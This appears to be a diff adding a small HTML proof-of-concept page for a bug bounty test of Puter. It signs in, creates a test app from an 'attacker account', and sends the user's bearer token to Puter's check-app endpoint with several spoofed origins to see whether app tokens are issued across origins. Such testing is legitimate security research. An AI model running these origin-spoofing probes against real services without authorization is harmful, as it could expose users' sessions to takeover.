@@ -1,0 +1,76 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Puter bug bounty test</title>
+<script src="https://js.puter.com/v2/"></script>
+<style>
+body{font-family:system-ui,sans-serif;max-width:720px;margin:24px auto;padding:0 16px;background:#fdf7fb;color:#333}
+button{display:block;width:100%;padding:14px;margin:10px 0;font-size:16px;border:0;border-radius:10px;background:#e8a2c8;color:#fff}
+pre{white-space:pre-wrap;word-break:break-word;background:#fff;border:1px solid #f0d7e6;border-radius:10px;padding:12px}
+</style>
+</head>
+<body>
+<h1>Puter bug bounty test</h1>
+<p>Authorized test by Paopaochan with own test accounts only.</p>
+<button id="signin">1. Sign in to Puter</button>
+<button id="whoami">2. Who am I</button>
+<button id="createapp">3. Create test app (attacker account)</button>
+<button id="check">4. Check-app from different-port origin</button>
+<pre id="out">Ready.</pre>
+<script>
+const out = document.getElementById('out');
+const log = (label, value) => {
+  out.textContent += '\n\n' + label + ':\n' +
+    (typeof value === 'string' ? value : JSON.stringify(value, null, 2));
+};
+const APP_NAME = 'paopao-puter-test';
+const INDEX_URL = location.origin + location.pathname;
+
+document.getElementById('signin').onclick = async () => {
+  try { await puter.auth.signIn(); log('signed in', await puter.auth.getUser()); }
+  catch (e) { log('sign in error', String(e)); }
+};
+document.getElementById('whoami').onclick = async () => {
+  try { log('user', await puter.auth.getUser()); }
+  catch (e) { log('whoami error', String(e)); }
+};
+document.getElementById('createapp').onclick = async () => {
+  try {
+    const app = await puter.apps.create(APP_NAME, INDEX_URL, 'Paopao Puter Test');
+    log('app created', {name: app.name, uid: app.uid, index_url: app.index_url});
+  } catch (e) { log('create app error', String(e && e.message || e)); }
+};
+document.getElementById('check').onclick = async () => {
+  const origins = [
+    INDEX_URL.replace(/\/$/, ''),
+    location.protocol + '//' + location.hostname + ':8443',
+    'http://' + location.hostname,
+    'https://other.example.test'
+  ];
+  for (const origin of origins) {
+    try {
+      const res = await fetch('https://api.puter.com/auth/check-app', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'Authorization': 'Bearer ' + puter.authToken,
+          'X-Bug-Bounty': 'Paopaochan'
+        },
+        body: JSON.stringify({origin})
+      });
+      const data = await res.json().catch(() => ({}));
+      log('check-app ' + origin, {
+        status: res.status,
+        app_uid: data.app_uid || null,
+        authenticated: data.authenticated ?? null,
+        token_issued: Boolean(data.token),
+        username: data.user && data.user.username || null
+      });
+    } catch (e) { log('check-app error ' + origin, String(e)); }
+  }
+};
+</script>
+</body>
+</html>
